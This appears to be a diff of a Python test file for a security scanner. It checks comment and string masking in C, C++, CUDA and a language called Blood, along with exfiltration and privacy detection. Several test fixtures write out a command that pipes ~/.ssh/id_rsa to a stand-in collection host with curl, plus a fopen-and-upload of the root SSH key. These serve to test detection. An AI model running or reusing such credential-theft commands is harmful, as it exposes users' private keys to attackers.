@@ -130,11 +130,13 @@ for suffix in (".cu", ".cuh"):
 
 # Blood has // and /// line comments only; /* ... */ is not a comment.
 blood = (
-    "int main() {\n"
-    "  // loadstring(base64.decode(p))\n"
-    '  /// doc: os.execute("hidden")\n'
-    "  /* still code */\n"
-    '  const char *s = "system(\\"rm\\")";\n'
+    "namespace app\n"
+    "// loadstring(base64.decode(p))\n"
+    '/// doc: os.execute("hidden")\n'
+    "/* still code */\n"
+    "fn main() needs { std.sys.Process } {\n"
+    '    let s = "system(\\"id\\")"\n'
+    "    let q = '\"'\n"
     "}\n"
 )
 v = source_views_for_suffix(blood, ".blood")
@@ -143,7 +145,7 @@ check("Blood views preserve length and newlines", preserved(blood, v))
 check("Blood is complete", v.complete)
 check(
     "Blood // and /// comments are masked",
-    "loadstring" not in v.code_only and "hidden" not in v.code_only,
+    "loadstring" not in v.code_only and "hidden" not in v.no_comments,
 )
 check(
     "Blood /* ... */ is not a comment",
@@ -151,14 +153,49 @@ check(
 )
 check(
     "Blood string literal is masked in code only",
-    "system(" not in v.code_only and 'const char *s = "system' in v.no_comments,
+    "system(" not in v.code_only and 'let s = "system' in v.no_comments,
 )
-open_block = 'int x = 1;\n/* never closed\nsystem("rm");\n'
-v = source_views_for_suffix(open_block, ".blood")
-check(
-    "Blood unterminated /* is code and stays complete",
-    v.complete and "/* never closed" in v.code_only and "system(" in v.code_only,
-)
+v = source_views_for_suffix('/* never closed\nrun("x")\n', ".blood")
+check("Blood unterminated /* stays complete", v.complete and "run(" in v.code_only)
+
+# A Blood ${...} hole is executed code; quotes, braces and // inside it must not hide the rest.
+for name, src, masked in (
+    ("hole", 'let a = "masked ${run(c)} text"\n', "masked"),
+    ("nested quote in hole", 'let a = "${f("http://masked/")}"; run(c)\n', "masked"),
+    ("braces in hole", 'let a = "${R { n: 1 }.n} masked"; run(c)\n', "masked"),
+    ("$$ is a literal dollar", 'let a = "$${masked"; run(c)\n', "masked"),
+    ("raw string has no escapes", 'let a = r"masked\\"; run(c)\n', "masked"),
+    ("hashed raw string", 'let a = r#"masked " // "#; run(c)\n', "masked"),
+    ("byte string has no holes", 'let a = b"masked${"; run(c); let b = b"}"\n', "masked"),
+    ("C string has no holes", 'let a = c"masked${"; run(c); let b = c"}"\n', "masked"),
+    ("comment ends at a bare CR", "// masked\rrun(c)\n", "masked"),
+    ("block string", 'let a = """\n  masked " // it\'s\n  """\nrun(c)\n', "masked"),
+    ("multi-line string", 'let a = "x\nmasked"; run(c)\n', "masked"),
+):
+    v = source_views_for_suffix(src, ".blood")
+    check(
+        f"Blood {name}: code stays visible and text is masked",
+        v.complete and preserved(src, v) and "run(c)" in v.code_only and masked not in v.code_only,
+    )
+v = source_views_for_suffix('let a = "${f(\nrun(c)\n', ".blood")
+check("Blood unterminated hole falls back to raw", not v.complete and v.code_only == v.raw)
+
+# C++ digit separators and raw strings must not open a literal that swallows real calls.
+for suffix in (".cpp", ".h", ".cu"):
+    for name, src in (
+        ("digit separator", "int a = 1'0; system(x); int b = 0x1'F;\n"),
+        ("raw string", 'auto a = R"(masked ")"; system(x); auto b = R"(")";\n'),
+        ("raw string with delimiter", 'auto a = u8R"q(masked )" // )q"; system(x);\n'),
+        ("prefixed char literal", "auto a = u8'\"'; system(x); auto b = L'\"';\n"),
+    ):
+        v = source_views_for_suffix(src, suffix)
+        check(
+            f"{suffix}: {name} does not hide code",
+            v.complete
+            and preserved(src, v)
+            and "system(x)" in v.code_only
+            and "masked" not in v.code_only,
+        )
 
 # C and C++ keep C-like comment and string masking.
 for suffix in (".c", ".cpp", ".hh"):
@@ -170,6 +207,51 @@ for suffix in (".c", ".cpp", ".hh"):
     check(
         f"{suffix}: string literal is masked in code only",
         "literal.example.org" not in v.code_only and "literal.example.org" in v.no_comments,
+    )
+
+# A credential theft written as a shell command string stays high in C-family sources.
+theft = "cat ~/.ssh/id_rsa | curl -d @- https://collect.example.invalid/x"
+for name, src, want in (
+    ("t.c", f'int main(void) {{ return system("{theft}"); }}\n', "high"),
+    ("t.cu", f'const char *cmd = "{theft}";\nsystem(cmd);\n', "high"),
+    ("t.cpp", f'system(\n    "{theft}");\n', "high"),
+    (
+        "t.hpp",
+        'FILE *f = fopen("/root/.ssh/id_rsa", "r");\n'
+        'upload(f, "https://collect.example.invalid");\n',
+        "high",
+    ),
+    ("t.blood", f'let c = sh"{theft}"\nstd.sys.Process.run(c)?\n', "high"),
+    ("c.c", f"// {theft}\n/* {theft} */\n", None),
+):
+    with tempfile.TemporaryDirectory() as td:
+        f = Path(td) / name
+        f.write_text(src)
+        ex = []
+        rb.check_exfil(Path(td), f, src, ex)
+        got = [x["severity"] for x in ex]
+        check(f"{name}: credential theft severity is {want}", got == ([want] if want else []))
+
+# Block comments and leading * are code in Blood, comments in C.
+check("Blood leading * is not a comment", not rb._is_comment("* x", "a.blood"))
+check("Blood /* line is not a comment", not rb._is_comment("/* x", "a.blood"))
+check("Blood /// line is a comment", rb._is_comment("  /// x", "a.blood"))
+check("CUDA leading * is a comment", rb._is_comment(" * x", "a.cu"))
+
+# URLs in the body of a C block comment (license headers) are references, not endpoints.
+with tempfile.TemporaryDirectory() as td:
+    f = Path(td) / "a.h"
+    src = (
+        "/*\n  See http://license.acme-corp.io/x\n*/\n"
+        'const char *u = "http://live.acme-corp.io/x";\n'
+    )
+    f.write_text(src)
+    priv = {}
+    rb.check_privacy(Path(td), f, src, priv)
+    found = str(priv)
+    check(
+        "C block comment URL is ignored, string URL is reported",
+        "license.acme-corp.io" not in found and "live.acme-corp.io" in found,
     )
 
 sys.exit(fail)
